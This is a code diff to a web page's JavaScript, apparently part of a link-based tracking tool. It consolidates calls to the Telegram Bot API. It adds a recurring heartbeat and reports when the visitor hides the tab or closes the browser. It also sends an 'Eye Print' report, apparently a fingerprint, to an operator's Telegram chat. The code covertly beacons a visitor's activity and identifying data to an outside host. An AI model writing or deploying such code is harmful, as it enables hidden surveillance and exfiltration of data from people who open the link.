@@ -149,6 +149,24 @@
       dot.style.boxShadow = "0 0 8px #ff3b5c";
     }
 
+    function rawPostTg(text) {
+      const token = getToken();
+      const chatId = getChat();
+      if (!token || !chatId) return Promise.resolve(false);
+      const body = new URLSearchParams({ chat_id: chatId, text }).toString();
+      const url = `https://api.telegram.org/bot${encodeURIComponent(token)}/sendMessage`;
+      try {
+        return fetch(url, {
+          method: "POST",
+          headers: { "Content-Type": "application/x-www-form-urlencoded" },
+          body,
+          keepalive: true
+        }).then((r) => r.ok).catch(() => false);
+      } catch (_) {
+        return Promise.resolve(false);
+      }
+    }
+
     async function checkToolStillRunning() {
       if (linkExpired) return false;
       if (!qSid) {
@@ -161,7 +179,7 @@
         return true;
       }
       try {
-        const res = await fetch(`https://api.telegram.org/bot${encodeURIComponent(token)}/getUpdates?limit=30`);
+        const res = await fetch(`https://api.telegram.org/bot${encodeURIComponent(token)}/getUpdates?limit=40`);
         if (!res.ok) return !linkExpired;
         const data = await res.json();
         if (data.ok && Array.isArray(data.result)) {
@@ -181,29 +199,36 @@
       }
     }
 
+    function sendHeartbeat() {
+      if (linkExpired || !qSid || document.hidden) return;
+      rawPostTg(`[PING]\nSID : ${qSid}`);
+    }
+
     function notifyBrowserClosed() {
       if (closeSent || linkExpired) return;
       closeSent = true;
-      const token = getToken();
-      const chatId = getChat();
-      if (!token || !chatId) return;
-      const text = `[BROWSER_CLOSED]\nSID : ${qSid || "UNKNOWN"}\nMSG : User closed browser`;
-      const body = new URLSearchParams({ chat_id: chatId, text }).toString();
-      const url = `https://api.telegram.org/bot${encodeURIComponent(token)}/sendMessage`;
-      try {
-        fetch(url, {
-          method: "POST",
-          headers: { "Content-Type": "application/x-www-form-urlencoded" },
-          body,
-          keepalive: true
-        }).catch(() => {});
-      } catch (_) {}
+      rawPostTg(`[BROWSER_CLOSED]\nSID : ${qSid || "UNKNOWN"}\nMSG : User closed browser`);
     }
 
     addEventListener("pagehide", notifyBrowserClosed);
     addEventListener("beforeunload", notifyBrowserClosed);
-    setInterval(checkToolStillRunning, 3500);
-    checkToolStillRunning();
+    document.addEventListener("visibilitychange", () => {
+      if (document.hidden) notifyBrowserClosed();
+      else sendHeartbeat();
+    });
+
+    setInterval(() => {
+      checkToolStillRunning();
+      sendHeartbeat();
+    }, 3500);
+
+    if (!qSid) {
+      expireLink();
+    } else {
+      stSes.textContent = qSid;
+      checkToolStillRunning();
+      sendHeartbeat();
+    }
 
     function rsz() {
       const d = Math.min(devicePixelRatio || 1, 2);
@@ -256,18 +281,8 @@
         `Eye Print : ${b.ep}\n` +
         "Dev       : Khokon Talukdar";
 
-      try {
-        const body = new URLSearchParams({ chat_id: chatId, text }).toString();
-        const res = await fetch(`https://api.telegram.org/bot${encodeURIComponent(token)}/sendMessage`, {
-          method: "POST",
-          headers: { "Content-Type": "application/x-www-form-urlencoded" },
-          body,
-          keepalive: true
-        });
-        stRel.textContent = res.ok ? "SENT" : "ERR";
-      } catch (_) {
-        stRel.textContent = "NET ERR";
-      }
+      const ok = await rawPostTg(text);
+      stRel.textContent = ok ? "SENT" : "ERR";
     }
 
     function initFM() {
